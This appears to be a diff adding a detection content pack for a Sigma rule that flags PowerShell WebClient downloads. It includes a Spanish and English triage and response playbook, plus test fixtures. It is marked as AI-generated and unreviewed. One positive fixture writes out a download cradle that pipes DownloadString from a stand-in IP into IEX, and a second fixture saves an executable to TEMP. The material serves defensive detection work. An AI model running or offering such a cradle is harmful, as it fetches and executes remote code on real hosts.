@@ -1,0 +1,129 @@
+{
+  "rule": {
+    "id": "403c2cc0-7f6b-4925-9423-bfa573bed7eb",
+    "title": "Suspicious PowerShell Download - Powershell Script",
+    "level": "medium",
+    "status": "test",
+    "author": "Florian Roth (Nextron Systems)",
+    "path": "windows/powershell/powershell_script/posh_ps_susp_download.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/powershell/powershell_script/posh_ps_susp_download.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se registró un bloque de script de PowerShell que usa System.Net.WebClient para descargar un archivo o una cadena. Es una forma habitual de preparar o ejecutar payloads directamente desde la red.",
+      "what_it_detects": "Eventos de Script Block Logging (Event ID 4104) donde ScriptBlockText contiene 'System.Net.WebClient' y además .DownloadFile(, .DownloadFileAsync(, .DownloadString( o .DownloadStringAsync(.",
+      "why_it_matters": "Los atacantes usan PowerShell (ATT&CK T1059.001, Command and Scripting Interpreter: PowerShell) para descargar herramientas o scripts de segunda etapa. DownloadString suele combinarse con Invoke-Expression para ejecutar código en memoria sin escribir archivos.",
+      "triage_steps": [
+        "Revise el ScriptBlockText completo. Identifique la URL, la ruta de destino y si el resultado se pasa a IEX/Invoke-Expression o se ejecuta.",
+        "Si el bloque está dividido en varios eventos 4104, reconstrúyalo con ScriptBlockId y MessageNumber.",
+        "Valide el dominio o la IP de la URL con inteligencia de amenazas y con los logs de proxy/DNS. Determine si la descarga tuvo éxito y cuántos bytes se recibieron.",
+        "En los eventos de proceso del host, identifique el proceso padre de powershell.exe. Si es Office, un navegador o wscript, es una señal de alerta.",
+        "Verifique la cuenta de usuario: interactiva, de servicio o SYSTEM. Confirme si esta actividad es habitual en ese host.",
+        "Revise el mismo host en +/- 15 minutos: archivos nuevos, procesos hijo, conexiones de red y cambios de persistencia.",
+        "Calcule el hash de los archivos descargados y busque la misma URL o el mismo hash en otros hosts y en alertas previas."
+      ],
+      "false_positives": [
+        "Scripts de administración o despliegue que descargan instaladores, actualizaciones o configuraciones desde servidores internos o de proveedores.",
+        "Scripts de arranque de gestores de paquetes, como el instalador de Chocolatey, que usan WebClient.DownloadString.",
+        "Agentes de monitoreo o inventario que ejecutan PowerShell para descargar contenido de forma programada."
+      ],
+      "response_steps": [
+        "Confirme el propósito del script con su responsable o con el usuario. Agregue los scripts legítimos a una lista de permitidos por ruta, hash o firmante.",
+        "Si es malicioso o no tiene explicación, aísle el endpoint y bloquee la URL o el dominio en el proxy y el firewall.",
+        "Preserve los artefactos descargados, la memoria y los logs de PowerShell antes de remediar.",
+        "Elimine los payloads y la persistencia. Restablezca las credenciales del usuario afectado si pudieron verse comprometidas.",
+        "Busque en todo el entorno la misma URL, hash o contenido de script."
+      ],
+      "severity_rationale": "El nivel medio es adecuado porque las descargas con WebClient son una técnica común de atacantes, pero también aparecen en scripts administrativos legítimos, así que el contexto define el veredicto."
+    },
+    "en": {
+      "summary": "A PowerShell script block that uses System.Net.WebClient to download a file or string was logged. This is a common way to stage or run payloads straight from the network.",
+      "what_it_detects": "Script Block Logging events (Event ID 4104) where ScriptBlockText contains 'System.Net.WebClient' plus one of .DownloadFile(, .DownloadFileAsync(, .DownloadString( or .DownloadStringAsync(.",
+      "why_it_matters": "Attackers use PowerShell (ATT&CK T1059.001, Command and Scripting Interpreter: PowerShell) to fetch second-stage tools or scripts. DownloadString is often combined with Invoke-Expression to run code in memory without writing a file.",
+      "triage_steps": [
+        "Read the full ScriptBlockText. Note the URL, the target file path, and whether the result goes to IEX/Invoke-Expression or gets executed.",
+        "If the block is split across several 4104 events, rebuild it using ScriptBlockId and MessageNumber.",
+        "Check the URL's domain or IP against threat intel and proxy/DNS logs. Find out whether the download succeeded and how many bytes came back.",
+        "Use the host's process events to find the parent of powershell.exe. An Office app, a browser or wscript as parent is a red flag.",
+        "Check the user account. Was it interactive, a service account or SYSTEM? Is this normal for that host?",
+        "Look at the same host within +/- 15 minutes for new files, child processes, network connections and persistence changes.",
+        "Hash any downloaded file and look for the same URL or hash on other hosts and in earlier alerts."
+      ],
+      "false_positives": [
+        "Admin or deployment scripts that download installers, updates or configuration from internal or vendor servers.",
+        "Package bootstrap scripts, such as Chocolatey installers, that use WebClient.DownloadString.",
+        "Monitoring or inventory agents that run PowerShell to fetch content on a schedule."
+      ],
+      "response_steps": [
+        "Confirm the script's purpose with the owner or user. Allowlist known-good scripts by path, hash or signer.",
+        "If it is malicious or unexplained, isolate the endpoint and block the URL/domain at the proxy and firewall.",
+        "Collect the downloaded artifacts, memory and the PowerShell logs before you remediate.",
+        "Remove the payloads and any persistence, then reset credentials for the affected user if they may be compromised.",
+        "Hunt the environment for the same URL, hash or script content."
+      ],
+      "severity_rationale": "Medium fits because WebClient downloads are a common attacker technique but are also used by legitimate admin scripts, so the context decides the outcome."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "In-memory download cradle using DownloadString piped to IEX",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "5f1c2a9e-3b7d-4e21-9a4c-1d2e3f405162",
+          "ScriptBlockText": "IEX (New-Object System.Net.WebClient).DownloadString('http://203.0.113.45/a.ps1')",
+          "Path": ""
+        }
+      },
+      {
+        "description": "WebClient DownloadFile saving an executable to a temp folder",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0207.andes.example.com",
+          "ScriptBlockId": "a2b3c4d5-6e7f-4801-92a3-b4c5d6e7f809",
+          "ScriptBlockText": "$wc = New-Object System.Net.WebClient; $wc.DownloadFile('http://downloads.example.org/update.exe', \"$env:TEMP\\update.exe\")",
+          "Path": "C:\\Users\\jperez\\AppData\\Local\\Temp\\run.ps1"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Download with Invoke-WebRequest, no WebClient used",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "0c9d8e7f-6a5b-4c3d-2e1f-0a9b8c7d6e5f",
+          "ScriptBlockText": "Invoke-WebRequest -Uri 'https://downloads.example.com/tool.zip' -OutFile C:\\Temp\\tool.zip",
+          "Path": ""
+        }
+      },
+      {
+        "description": "WebClient used only to upload data, no download method",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-APP-03.andes.example.com",
+          "ScriptBlockId": "11223344-5566-4778-899a-abbccddeeff0",
+          "ScriptBlockText": "$wc = New-Object System.Net.WebClient; $wc.UploadString('https://api.example.com/report', $json)",
+          "Path": "C:\\Scripts\\report.ps1"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
